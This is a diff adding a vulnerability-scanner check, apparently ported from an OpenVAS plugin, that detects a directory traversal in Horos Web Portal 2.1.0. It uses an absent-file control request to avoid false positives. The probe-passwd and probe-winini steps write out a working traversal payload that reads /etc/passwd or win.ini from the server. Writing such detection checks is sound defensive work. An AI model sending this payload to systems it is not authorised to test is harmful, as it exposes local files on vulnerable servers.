@@ -1,0 +1,117 @@
+# Horos Web Portal 2.1.0 — directory traversal (no CVE)
+#
+# The portal's file handler resolves "..." sequences mixed with "//" to parent directories, so
+# GET /.../...//.../...//…/etc/passwd returns an arbitrary local file.
+#
+# Detection (QoD 75, category file-read): the landing page must carry the Horos name. A verbatim
+# HTTP/1.0 GET (tcp_connect, so nothing normalises the path) climbs with ".../...//" x10 to
+# /etc/passwd and, failing that, windows/win.ini, and must return a passwd entry or a [fonts]
+# section. Control: the same request for an absent file must NOT return it, so a server that answers
+# every request with file content is not reported.
+#
+# Ported from OpenVAS/Greenbone NVT 2016/gb_horos_dir_trav.nasl (GPL-2.0-only).
+# Improvement: absent-file control request.
+uid: f22d9f49-4a98-401c-9177-22e4ecbedadc
+name: "Horos Web Portal directory traversal"
+description: |
+  The Horos Web Portal (the web interface of the Horos DICOM viewer) resolves ".../...//" sequences in the
+  request path to parent directories, so a remote unauthenticated attacker can read local files of the server.
+
+  The test checks that the site is a Horos portal, requests a path that climbs to /etc/passwd (or win.ini) and
+  reports the server when the file content comes back, while the same request for an absent file returns none.
+  Only a world-readable file is read; nothing is changed on the target.
+cves: []
+severity: high
+category: file-read
+confidence_base: 0.30
+tags: [horos, directory-traversal, file-read, dicom]
+services: [http, https]
+ports: [3333]
+author: noctis
+version: "1.0.0"
+
+steps:
+  - id: gen
+    action: script
+    code: |
+      #{ ab: "noctis-absent-" + rand_hex(5) }
+    store_as: g
+
+  - id: init-h
+    action: set_var
+    var_name: h
+    var_value: {connected: false, banner: ""}
+
+  - id: init-p
+    action: set_var
+    var_name: p
+    var_value: {connected: false, banner: ""}
+
+  - id: init-w
+    action: set_var
+    var_name: w
+    var_value: {connected: false, banner: ""}
+
+  - id: init-c
+    action: set_var
+    var_name: c
+    var_value: {connected: false, banner: ""}
+
+  - id: landing
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET / HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    timeout_secs: 10
+    store_as: h
+
+  - id: probe-passwd
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET /.../...//.../...//.../...//.../...//.../...//.../...//.../...//.../...//.../...//.../...//etc/passwd HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    condition: "h.connected == true && type_of(h.banner) == \"string\" && h.banner.contains(\"Horos\")"
+    timeout_secs: 10
+    store_as: p
+
+  - id: probe-winini
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET /.../...//.../...//.../...//.../...//.../...//.../...//.../...//.../...//.../...//.../...//windows/win.ini HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    condition: "p.connected == true && !(type_of(p.banner) == \"string\" && egrep(\"root:[^:]*:0:0\", p.banner) != \"\")"
+    timeout_secs: 10
+    store_as: w
+
+  - id: control
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET /.../...//.../...//.../...//.../...//.../...//.../...//.../...//.../...//.../...//.../...//etc/{{g.ab}} HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    condition: "p.connected == true"
+    timeout_secs: 10
+    store_as: c
+
+  - id: verdict
+    action: script
+    code: |
+      let pb = if type_of(p.banner) == "string" { p.banner } else { "" };
+      let wb = if type_of(w.banner) == "string" { w.banner } else { "" };
+      let cb = if type_of(c.banner) == "string" { c.banner } else { "" };
+      let pre = "root:[^:]*:0:0";
+      let hit_p = pb.starts_with("HTTP/1.") && egrep(pre, pb) != "";
+      let hit_w = wb.starts_with("HTTP/1.") && wb.contains("[fonts]");
+      let ctl_dirty = egrep(pre, cb) != "" || cb.contains("[fonts]");
+      #{ hit: (hit_p || hit_w) && c.connected == true && !ctl_dirty, file: if hit_p { "/etc/passwd" } else { "win.ini" } }
+    store_as: res
+
+  - id: report
+    action: match
+    source: res.hit
+    pattern: "^true$"
+    condition: "res.hit"
+    on_match:
+      finding:
+        title: "Horos Web Portal directory traversal"
+        description: "The Horos Web Portal returned the content of a local file selected through a traversal path, while the same request for an absent file returned none."
+        remediation: "Upgrade Horos to a release that fixes the web portal path handling, or do not expose the web portal to untrusted networks."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "GET /.../...//<x10>{{res.file}} returned the file content"
+      stop: true
